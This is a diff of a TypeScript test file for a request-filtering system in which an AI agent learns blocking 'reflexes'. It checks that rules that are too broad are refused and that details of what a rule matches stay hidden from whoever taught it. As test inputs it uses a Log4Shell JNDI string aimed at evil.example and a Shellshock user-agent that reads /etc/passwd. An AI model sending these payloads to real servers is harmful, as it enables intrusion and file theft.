@@ -43,11 +43,11 @@ const { retireReflex } = await import("../src/reflex.ts");
 const RUN = randomBytes(2).toString("hex");
 const LOG4J = (n: string | number) => `\${jndi:ldap://evil.example/${n}}`;
 
-// The quiz as the mock plays it, plus two agents that ask for reflexes they shouldn't get: one far
-// too broad (every sign-up body has it), one on a run that answers 200. The ops agent's message is
-// kept, to see what it is told.
+// The quiz as the mock plays it, plus agents that ask for reflexes they shouldn't get: the shape
+// of every sign-up's body, a prefix an ordinary player's name has, and one on a run that answers
+// 200. The ops agent's message is kept, to see what it is told.
 let opsMessage = "";
-const tried: { broad?: { error?: string }; ok200?: { ok?: boolean } } = {};
+const tried: { shape?: { error?: string }; broad?: { error?: string }; ok200?: { ok?: boolean } } = {};
 const engine = new MockEngine(async (p) => {
   if (p.profile.kind === "ops") {
     opsMessage = p.message;
@@ -58,8 +58,9 @@ const engine = new MockEngine(async (p) => {
     tried.ok200 = await p.call("learn_reflex", { where: "header:user-agent", op: "prefix", value: "teacher/200", reply: "No.", why: "a run that then answers 200" });
     return { status: 200, content_type: "application/json", body: "{}", cache: "none" };
   }
-  if (r.path === "/api/register" && (r.body ?? "").includes('"teachbroad')) {
-    tried.broad = await p.call("learn_reflex", { where: "body", op: "contains", value: '"username":"', reply: "No.", why: "far too broad: every sign-up has this" });
+  if (r.path === "/api/register" && (r.body ?? "").includes('"player_tb')) {
+    tried.shape = await p.call("learn_reflex", { where: "body", op: "contains", value: '"username":"', reply: "No.", why: "far too broad: every sign-up has this" });
+    tried.broad = await p.call("learn_reflex", { where: "body:username", op: "prefix", value: "player_", reply: "No.", why: "too broad: an ordinary player's name starts like this" });
     return { status: 422, content_type: "application/json", body: JSON.stringify({ error: "No." }), cache: "none" };
   }
   return quiz(p);
@@ -174,10 +175,14 @@ describe("reflexes on a running instance", { skip: !supported && "needs Node 24 
   });
 
   it("a reflex that would turn away an ordinary sign-up is refused, and so is one from a run that didn't refuse", async () => {
+    const ordinary = await send("POST", "/api/register", { ip: "198.51.100.49", ua: "Mozilla/5.0 (player)", body: { username: `player_${RUN}`, password: "longenough1" } });
+    assert.equal(ordinary.status, 201);
     const n = reflexes().length;
-    const r = await send("POST", "/api/register", { ip: "198.51.100.50", ua: "Mozilla/5.0 (broad)", body: { username: `teachbroad_${RUN}`, password: "longenough1" } });
+    const r = await send("POST", "/api/register", { ip: "198.51.100.50", ua: "Mozilla/5.0 (broad)", body: { username: `player_tb${RUN}`, password: "longenough1" } });
     assert.equal(r.status, 422);
-    assert.match(tried.broad?.error ?? "", /would have turned away \d+ of the last \d+ requests on this route that were answered normally/);
+    assert.match(tried.shape?.error ?? "", /spans the body's keys or punctuation/);
+    assert.match(tried.broad?.error ?? "", /would turn away requests on this route that were answered normally/);
+    assert.doesNotMatch(tried.broad?.error ?? "", /\d+ of/, "yes or no, never how many");
     const ok = await send("GET", "/api/teach-200", { ip: "198.51.100.51", ua: "teacher/200 (test)" });
     assert.equal(ok.status, 200);
     assert.equal(tried.ok200?.ok, true, "the tool accepted it: the run hadn't answered yet");
@@ -222,6 +227,27 @@ describe("reflexes on a running instance", { skip: !supported && "needs Node 24 
     const a = await send("GET", "/_ia/activity", me);
     const item = a.json.items.find((x: { path: string }) => x.path === "/api/x1");
     assert.deepEqual([item?.handled_by, item?.status], ["reflex", 404]);
+  });
+
+  it("whoever taught a reflex sees that it was learned, never what it matches", async () => {
+    const me = { ip: "198.51.100.71", ua: "() { :; }; /bin/cat /etc/passwd", session: randomBytes(16).toString("hex") };
+    assert.equal((await send("GET", "/api/cgi-bin/status", me)).via, "agent");
+    const own = await send("GET", "/_ia/activity", me);
+    const trace = own.json.items.find((x: { path: string }) => x.path === "/api/cgi-bin/status")?.job?.trace as { kind: string; name?: string; args?: string; result?: string; where?: string; learned?: boolean }[];
+    const tool = trace.find((s) => s.kind === "tool" && s.name === "learn_reflex");
+    const step = trace.find((s) => s.kind === "reflex");
+    assert.deepEqual([tool?.args, tool?.result, step?.learned, step?.where], ["", '{"ok":true}', true, ""]);
+    assert.doesNotMatch(JSON.stringify(trace), /\(\) \{ :;/);
+    // the owner sees all of it
+    const owner = await send("GET", "/_ia/activity", { session: me.session });
+    const full = owner.json.items.find((x: { path: string }) => x.path === "/api/cgi-bin/status")?.job?.trace as { kind: string; name?: string; args?: string }[];
+    assert.match(full.find((s) => s.kind === "tool" && s.name === "learn_reflex")?.args ?? "", /\(\) \{ :;/);
+  });
+
+  it("on sign-up the reflex answers before the app's own code runs: no password check, no hashing", async () => {
+    // too short a password: the app's own code would say so, if it ran first
+    const r = await send("POST", "/api/register", { ip: "198.51.100.72", ua: "Mozilla/5.0 (s9)", body: { username: `admin_${RUN}`, password: "short" } });
+    assert.deepEqual([r.status, r.via, r.json], [422, "reflex", { error: "That name is reserved. Pick another." }]);
   });
 
   it("the ops agent is told the counts and who is replaying, never what a reflex matches", async () => {
